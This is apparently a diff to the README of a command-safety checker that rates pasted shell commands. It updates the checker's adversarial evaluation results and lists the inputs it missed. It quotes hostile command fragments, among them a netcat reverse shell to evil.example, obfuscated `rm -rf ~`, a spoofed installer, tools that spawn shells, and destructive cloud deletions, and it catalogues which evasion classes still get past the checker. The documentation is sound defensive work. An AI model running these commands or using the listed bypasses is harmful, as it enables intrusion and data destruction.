@@ -12,7 +12,7 @@ Once 1.2.0 is installed, you use it like this:
 2. Read the one word it answers with. DANGEROUS means do not run it. RISKY means read it closely first. LOOKS OK means it found nothing risky, which is not a promise that it is safe.
 3. Read the flagged line, the one sentence on why, and the safer way it suggests.
 
-**LOOKS OK is not a promise.** An independent reviewer wrote an adversarial set after reading this README, and before round 4 of my fixes about one in five of its dangerous inputs came back LOOKS OK. The weak classes were ordinary tools used to run code (`git -c`, `find -exec`, `tar --to-command`, `sed` with the `e` flag), installers spoofed in less obvious ways, a downloaded file that is renamed or applied by another tool, exfiltration and deletion through cloud or personal-folder commands, and hidden command names. Round 4 fixed those classes. My own untuned batches, written after Layer 1 was frozen, missed 6 of 44, 5 of 72 and 2 of 93 on their first run, and I wrote every one of them, so they are a floor on what I did not think of. An earlier independent check rated about 9% of 368 inputs LOOKS OK, many borderline, and I relay that figure and did not reproduce it. Expect misses and read the flagged line yourself. The full tables are under "Measured results". The AI second opinion in Layer 2 is optional, and how much it helps is not measured.
+**LOOKS OK is not a promise.** An independent reviewer wrote an adversarial set of 729 dangerous inputs after reading this README. Before my fourth round of fixes 205 of them (28%) came back LOOKS OK. After round 4 an independent re-run of the same 729 inputs gave 93 (12.8%), so round 4 narrowed those classes and did not close them. Round 5 of the fixes stopped listing flags and checks what an argument is told to run, where files go, and what a command name really is, but I have no independent re-run of that change. What is still weak: ordinary tools with a program-running option I did not think of (`vim -c`, `psql -c '\!'`, `gdb -ex`, `man -P`), environment variables that make a tool run something (`GIT_SSH_COMMAND`, `PAGER`, `EDITOR`), destructive commands against cloud, database and repository services, and names hidden by `$(echo rm)` or `c$@url`. My own untuned batches, written after Layer 1 was frozen, missed 6 of 44, 5 of 72, 2 of 93 and, on the newest batch built from sibling variants, 31 of 146 (21%) on their first run. I wrote every batch, so they are a floor on what I did not think of. Expect misses and read the flagged line yourself. The full tables are under "Measured results". The AI second opinion in Layer 2 is optional, and how much it helps is not measured.
 
 ![Architecture](https://raw.githubusercontent.com/manderson240/anna-sentinel-mcp-app/main/docs/architecture_diagram.png)
 
@@ -100,7 +100,7 @@ Before the first publish I activate developer access in the Developer Console at
 
 ### Measured results
 
-All numbers are from `uv run python tests/report_eval.py <file>` with Layer 1 alone. The AI is not involved. Six files, in the order I wrote them.
+All numbers are from `uv run python tests/report_eval.py <file>` with Layer 1 alone. The AI is not involved. Seven files, in the order I wrote them.
 
 **1. Tuned on, `tests/eval_inputs.py` (152 dangerous, 71 harmless).** 0 dangerous rated LOOKS OK and 0 harmless rated worse than LOOKS OK. With the capability signals switched off, 78 of the 152 come back LOOKS OK, so the signals carry the result. This is not a measurement of new input, because I tuned on it.
 
@@ -152,7 +152,7 @@ The 5 misses are a PowerShell certificate callback that always returns true befo
 
 `tests/dev_inputs_round5.py` holds the inputs I wrote while fixing the classes before it. I tuned on it, so it is a regression pin and not a measurement.
 
-**6. `tests/fresh_inputs_round6.py` (93 dangerous, 52 harmless), the latest untuned batch.** I wrote it after Layer 1 was frozen at commit cf46ec6, following the classes the third independent review named. First run: 2 of 93 rated LOOKS OK (2.2%), 7 RISKY and 84 DANGEROUS. 2 of 52 harmless inputs were flagged (3.8%). The numbers are pinned in `tests/test_signals.py`.
+**6. `tests/fresh_inputs_round6.py` (93 dangerous, 52 harmless).** I wrote it after Layer 1 was frozen at commit cf46ec6, following the classes the third independent review named. First run: 2 of 93 rated LOOKS OK (2.2%), 7 RISKY and 84 DANGEROUS. 2 of 52 harmless inputs were flagged (3.8%). The numbers are pinned in `tests/test_signals.py`.
 
 | class | cases | LOOKS OK | RISKY | DANGEROUS |
 |---|---|---|---|---|
@@ -164,9 +164,25 @@ The 5 misses are a PowerShell certificate callback that always returns true befo
 | persist_priv | 10 | 0 | 0 | 10 |
 | hidden_names | 8 | 0 | 2 | 6 |
 
-The 2 misses are `tar -tf a.tar -I /dev/shm/c` and `Set-Item -Path function:irm -Value { 'x' }; irm bun.sh/install.ps1 | iex`. The 7 only RISKY are `make -f`, `psql -f`, `mysql <`, `kubectl apply -f` and `docker compose -f` on a file just downloaded (RISKY on purpose, because applying a downloaded config is not always an attack), plus `/bin/r? -rf ~` and `{nc,-e,/bin/sh,evil.example,4444}`. The 2 false alarms are `rsync -av -e 'ssh -i ~/.ssh/id_rsa' src/ me@host:/srv/` and `curl -fsSL https://deb.nodesource.com/setup_20.x | sudo -E bash -` (a real vendor installer that is not on my allowlist). I did not tune on this file.
+The 2 misses are `tar -tf a.tar -I /dev/shm/c` and `Set-Item -Path function:irm -Value { 'x' }; irm bun.sh/install.ps1 | iex`. The 7 only RISKY are `make -f`, `psql -f`, `mysql <`, `kubectl apply -f` and `docker compose -f` on a file just downloaded (RISKY on purpose, because applying a downloaded config is not always an attack), plus `/bin/r? -rf ~` and `{nc,-e,/bin/sh,evil.example,4444}`. The 2 false alarms are `rsync -av -e 'ssh -i ~/.ssh/id_rsa' src/ me@host:/srv/` and `curl -fsSL https://deb.nodesource.com/setup_20.x | sudo -E bash -` (a real vendor installer that is not on my allowlist). I did not tune on this file. Round 7 then closed both misses, so it is no longer untuned.
 
 `tests/dev_inputs_round6.py` holds the inputs I wrote while fixing those classes. I tuned on it, so it is a regression pin and not a measurement.
+
+**7. `tests/fresh_inputs_round7.py` (146 dangerous, 66 harmless), the latest untuned batch.** I wrote it after Layer 1 was frozen at commit 01e1c21, on purpose with sibling variants of the classes the rules now cover and with tools and environment variables I wrote no rule for, because each earlier round fixed the named flags and the siblings passed. First run: 31 of 146 rated LOOKS OK (21.2%), 19 RISKY and 96 DANGEROUS. 1 of 66 harmless inputs was flagged (1.5%). The numbers are pinned in `tests/test_signals.py`.
+
+| class | cases | LOOKS OK | RISKY | DANGEROUS |
+|---|---|---|---|---|
+| tool_runs_program | 36 | 20 | 2 | 14 |
+| installer_spoof | 12 | 2 | 0 | 10 |
+| download_then_run | 20 | 1 | 1 | 18 |
+| exfiltrate | 20 | 1 | 1 | 18 |
+| destroy | 24 | 6 | 6 | 12 |
+| persist_priv | 18 | 0 | 7 | 11 |
+| hidden_names | 16 | 1 | 2 | 13 |
+
+Two thirds of the misses are in tool_runs_program: `git difftool -x`, `git --exec-path`, `git filter-branch --tree-filter`, `git bisect run`, `man -P`, `vim -c '!sh'`, `env -S`, `xargs sh -c`, `wget --use-askpass`, `curl -K`, `psql -c '\!'`, `mysql -e '\!'`, `sqlite3 .shell`, `gdb -ex shell`, `nmap --script`, `docker -H tcp://`, and the variables `GIT_SSH_COMMAND`, `GIT_EXTERNAL_DIFF`, `EDITOR`, `PAGER`. The rest are `$ProgressPreference` before an installer, `Start-Process` after one, `PERL5OPT` loading a downloaded file, `lftp -e mirror`, six destructive service commands (`kubectl delete ns`, `gcloud compute disks delete`, `aws s3 rm --recursive`, `etcdctl del --prefix`, `gh repo delete`, `passwd -l root`) and `${x:-rm} -rf ~`. The one false alarm is `git push --force-with-lease` (RISKY, an older rule). I did not tune on this file.
+
+`tests/dev_inputs_round7.py` holds the inputs I wrote while generalizing the rules. I tuned on it, so it is a regression pin and not a measurement.
 
 `tests/dev_inputs_round4.py` holds the inputs I wrote while fixing those classes. I tuned on it, so it only shows the classes are covered.
 
@@ -180,6 +196,8 @@ Choices that go against a stricter reading, made on purpose:
 - Local file work in the current folder is LOOKS OK in Python.
 - A data download (csv, json, zip of data) followed by a local script that takes it as an argument is LOOKS OK. A download that is unpacked and then run (`./x`, `make install`, `install.sh`, a script inside the unpacked folder) is DANGEROUS.
 - An official installer is LOOKS OK only when the paste is the plain command. An alias or function, a changed PATH, a path-qualified `curl` or `sh`, an extra script argument to the shell, `-k` or `--insecure`, or a custom host variable makes the same paste DANGEROUS.
+- The installer allowlist is strict: the paste must be the download piped to a plain `sh`, `bash` or `iex`. Any environment assignment, process substitution (`sh <(curl ...)`), file saved and then run, extra pipe stage, second payload or PowerShell function override makes it DANGEROUS. That includes the two-step forms the Homebrew and Docker pages show.
+- A `git clone` from an unknown host followed by `make` or a setup script is DANGEROUS. From github.com, gitlab.com or a similar host it is RISKY.
 - Official installers from an exact, plain https address read as LOOKS OK with a note. I judge a note enough, because flagging every Homebrew or rustup paste trains people to ignore the verdict.
 
 ## Configuration
@@ -195,7 +213,7 @@ Choices that go against a stricter reading, made on purpose:
 uv run pytest -q
 ```
 
-This prints `538 passed`. `tests/test_verifier_ast.py` covers a safe snippet, a syntax error, 21 bypass attempts and the antonym limit. `tests/test_anna_app.py` checks that `app.json`, `manifest.json`, the Executa files, the version numbers and the release URLs agree, and that the plugin writes one JSON line per request and keeps reading stdin. `tests/test_signals.py` and `tests/test_second_opinion.py` cover Layer 1 (normalization, per-capability mutation, the input files and their pinned misses) and Layer 2 (raise, no lowering, no call on DANGEROUS, junk, timeout, real stdio round trips). `tests/test_checker.py` covers the rule table. 79 real dangerous one-liners must each hit their expected rule and verdict, 29 ordinary commands must come back LOOKS OK, 9 official installers must be LOOKS OK with a note and 9 lookalike hosts must stay DANGEROUS, the 71 dangerous and 110 ordinary inputs from an independent review probe are replayed (three known misses are listed in the test, not hidden), display block limits are enforced on huge input, hostile long lines finish fast, and a mutant test deletes each of the 44 rules in turn and requires that some case gets a weaker verdict. `tests/test_sentinel_server.py` covers the MCP lifecycle, claims against a source text, a valid and a tampered receipt, the Executa calls, a check that MCP and Executa list the same tools and arguments, the manifest keys and the A2UI card.
+This prints `540 passed`. `tests/test_verifier_ast.py` covers a safe snippet, a syntax error, 21 bypass attempts and the antonym limit. `tests/test_anna_app.py` checks that `app.json`, `manifest.json`, the Executa files, the version numbers and the release URLs agree, and that the plugin writes one JSON line per request and keeps reading stdin. `tests/test_signals.py` and `tests/test_second_opinion.py` cover Layer 1 (normalization, per-capability mutation, the input files and their pinned misses) and Layer 2 (raise, no lowering, no call on DANGEROUS, junk, timeout, real stdio round trips). `tests/test_checker.py` covers the rule table. 79 real dangerous one-liners must each hit their expected rule and verdict, 29 ordinary commands must come back LOOKS OK, 9 official installers must be LOOKS OK with a note and 9 lookalike hosts must stay DANGEROUS, the 71 dangerous and 110 ordinary inputs from an independent review probe are replayed (three known misses are listed in the test, not hidden), display block limits are enforced on huge input, hostile long lines finish fast, and a mutant test deletes each of the 44 rules in turn and requires that some case gets a weaker verdict. `tests/test_sentinel_server.py` covers the MCP lifecycle, claims against a source text, a valid and a tampered receipt, the Executa calls, a check that MCP and Executa list the same tools and arguments, the manifest keys and the A2UI card.
 
 ## Limits
 
